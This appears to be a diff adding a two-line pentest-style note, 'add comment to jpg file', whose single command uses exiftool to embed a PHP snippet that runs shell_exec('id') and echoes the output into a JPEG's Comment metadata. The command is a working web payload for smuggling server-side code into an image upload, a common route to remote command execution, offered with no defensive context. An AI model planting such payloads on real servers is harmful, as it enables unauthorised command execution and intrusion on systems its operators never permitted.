@@ -1,0 +1,2 @@
+add comment to jpg file:
+    exiftool -Comment='<?php $output = shell_exec("id"); echo "<pre>$output</pre>"; ?>' jpg.jpg
